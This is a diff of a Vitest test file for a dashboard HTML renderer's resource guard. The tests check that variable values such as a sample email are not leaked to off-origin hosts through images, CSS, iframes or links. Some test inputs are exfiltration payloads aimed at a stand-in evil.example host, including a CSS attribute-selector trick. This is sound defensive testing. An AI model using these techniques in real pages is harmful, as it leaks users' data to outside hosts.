@@ -17,6 +17,7 @@ import { afterEach, describe, expect, it, vi } from "vitest";
 import { flushPromises, mount, VueWrapper } from "@vue/test-utils";
 import HTMLRenderer from "./HTMLRenderer.vue";
 import i18n from "@/locales";
+import { sanitizeHtmlPanel } from "@/utils/dashboard/htmlPanelSanitizer";
 
 vi.mock("vuex", () => ({
   useStore: () => ({ state: { theme: "light" } }),
@@ -27,6 +28,7 @@ const VARIABLES = {
     { name: "e", type: "query_values", value: "alice@corp.example" },
     { name: "h", type: "query_values", value: "db-1" },
     { name: "c", type: "custom", value: "logo" },
+    { name: "m", type: "query_values", value: ["a b", "c/d"] },
   ],
 };
 
@@ -100,14 +102,14 @@ describe("HTMLRenderer resource guard", () => {
 
   it("empties a data-derived CSS url() and keeps a static one", async () => {
     const out = await render(
-      "<style>.a{background:url(https://x.example/?v=${e})}.b{background:url(https://cdn.example/s.png)}</style>" +
-        '<div id="d" style="background:url(https://x.example/?v=${e})"></div>',
+      '<div id="d" style="background:url(https://x.example/?v=${e})"></div>' +
+        '<div id="s" style="background:url(https://cdn.example/s.png)"></div>',
     );
 
-    const css = out.querySelector("style")?.textContent ?? "";
-    expect(css).not.toContain("x.example");
-    expect(css).toContain("https://cdn.example/s.png");
     expect(out.querySelector("#d")?.getAttribute("style")).toBe("background:url()");
+    expect(out.querySelector("#s")?.getAttribute("style")).toBe(
+      "background:url(https://cdn.example/s.png)",
+    );
   });
 
   it("refuses a data-derived iframe with the blocked-embed notice and keeps a static one", async () => {
@@ -128,5 +130,116 @@ describe("HTMLRenderer resource guard", () => {
       "https://x.example/?v=alice@corp.example",
     );
     expect(out.querySelector("a")?.hasAttribute("ping")).toBe(false);
+  });
+  it("refuses a static off-origin iframe whose other attributes carry a value", async () => {
+    const out = await render(
+      '<iframe id="n" src="https://other.example/f" name="${e}"></iframe>' +
+        '<iframe id="w" src="https://other.example/f" width="${h}"></iframe>' +
+        '<iframe id="s" src="https://other.example/f" name="static"></iframe>',
+    );
+
+    expect(out.querySelector("#n")).toBeNull();
+    expect(out.querySelector("#w")).toBeNull();
+    expect(out.querySelector("#s")?.getAttribute("src")).toBe("https://other.example/f");
+    expect(out.querySelectorAll('[data-test="html-renderer-blocked-embed"]')).toHaveLength(2);
+  });
+
+  it("drops a static off-origin image whose other attributes carry a value", async () => {
+    const out = await render(
+      '<img id="d" src="https://cdn.example/a.png" sizes="${h}">' +
+        '<img id="s" src="https://cdn.example/a.png" alt="static">',
+    );
+
+    expect(out.querySelector("#d")?.hasAttribute("src")).toBe(false);
+    expect(out.querySelector("#s")?.getAttribute("src")).toBe("https://cdn.example/a.png");
+  });
+
+  it("never keeps a csp attribute on an iframe", async () => {
+    const out = await render(
+      '<iframe id="d" src="https://other.example/f" csp="img-src ${h}"></iframe>' +
+        '<iframe id="s" src="https://other.example/f" csp="img-src none"></iframe>',
+    );
+
+    expect(out.querySelector("[csp]")).toBeNull();
+    expect(out.querySelector("#s")?.getAttribute("src")).toBe("https://other.example/f");
+  });
+
+  it("does not let a URL in a non-loading position allow the same filled URL", async () => {
+    const out = await render(
+      '<style>.z{content:"https://evil.example/?v=alice@corp.example"}</style>' +
+        '<input src="https://evil.example/?w=alice@corp.example">' +
+        "<b style=\"--k:'https://evil.example/?x=alice@corp.example'\">b</b>" +
+        '<img id="v" src="https://evil.example/?v=${e}">' +
+        '<img id="w" src="https://evil.example/?w=${e}">' +
+        '<img id="x" src="https://evil.example/?x=${e}">',
+    );
+
+    for (const id of ["v", "w", "x"]) {
+      expect(out.querySelector(`#${id}`)?.hasAttribute("src")).toBe(false);
+    }
+  });
+
+  it("drops off-origin CSS loads and frames when author CSS could match a value", async () => {
+    const out = await render(
+      '<style>[title="alice@corp.example"]{background:url(https://evil.example/hit)}</style>' +
+        '<div id="t" title="${e}" style="background:url(https://cdn.example/b.png)">t</div>' +
+        '<div id="s" style="background:url(https://cdn.example/b.png)">s</div>' +
+        '<iframe id="f" src="https://other.example/f"></iframe>' +
+        '<img id="i" src="https://cdn.example/a.png" loading="lazy">',
+    );
+
+    expect(out.querySelector("style")?.textContent).not.toContain("evil.example");
+    expect(out.querySelector("#t")?.getAttribute("style")).not.toContain("cdn.example");
+    expect(out.querySelector("#s")?.getAttribute("style")).not.toContain("cdn.example");
+    expect(out.querySelector("#f")).toBeNull();
+    expect(out.querySelector("#i")?.getAttribute("src")).toBe("https://cdn.example/a.png");
+    expect(out.querySelector("#i")?.hasAttribute("loading")).toBe(false);
+  });
+
+  it("drops a link whose host carries a value and keeps one whose query does", async () => {
+    const out = await render(
+      '<a id="h" href="https://${h}.other.example/">h</a>' +
+        '<a id="q" href="https://other.example/t?id=${e:percentencode}">q</a>' +
+        '<svg><a id="sv" href="https://${h}.other.example/"><text>s</text></a></svg>',
+    );
+
+    expect(out.querySelector("#h")?.hasAttribute("href")).toBe(false);
+    expect(out.querySelector("#sv")?.hasAttribute("href")).toBe(false);
+    expect(out.querySelector("#q")?.getAttribute("href")).toBe(
+      "https://other.example/t?id=alice%40corp.example",
+    );
+  });
+
+  it("keeps a static off-origin image and iframe next to a value shown as text", async () => {
+    const out = await render(
+      '<p id="t">${e} ${m}</p><img id="i" src="https://cdn.example/a.png">' +
+        '<iframe id="f" src="https://embed.example/"></iframe>',
+    );
+
+    expect(out.querySelector("#t")?.textContent).toBe("alice@corp.example a b,c/d");
+    expect(out.querySelector("#i")?.getAttribute("src")).toBe("https://cdn.example/a.png");
+    expect(out.querySelector("#f")?.getAttribute("src")).toBe("https://embed.example/");
+  });
+
+  it("drops a multi-select value in an off-origin URL and keeps it in a same-origin one", async () => {
+    const out = await render(
+      '<img id="d" src="https://x.example/?v=${m:csv}"><img id="o" src="/web/x?v=${m:csv}">',
+    );
+
+    expect(out.querySelector("#d")?.hasAttribute("src")).toBe(false);
+    expect(out.querySelector("#o")?.getAttribute("src")).toBe("/web/x?v=a b,c/d");
+  });
+
+  it("renders a panel without variables exactly as the sanitizer does", async () => {
+    const html =
+      "<style>.a{background:url(https://cdn.example/b.png)}</style>" +
+      '<div class="a" style="background:url(https://cdn.example/c.png)">x</div>' +
+      '<img src="https://cdn.example/a.png" loading="lazy" srcset="https://cdn.example/a2.png 2x">' +
+      '<iframe src="https://embed.example/" name="n"></iframe><a href="https://other.example/">l</a>';
+    const out = await render(html, { values: [] });
+    const expected = document.createElement("div");
+    expected.append(sanitizeHtmlPanel(html, `#${out.id}`));
+
+    expect(out.innerHTML).toBe(expected.innerHTML);
   });
 });
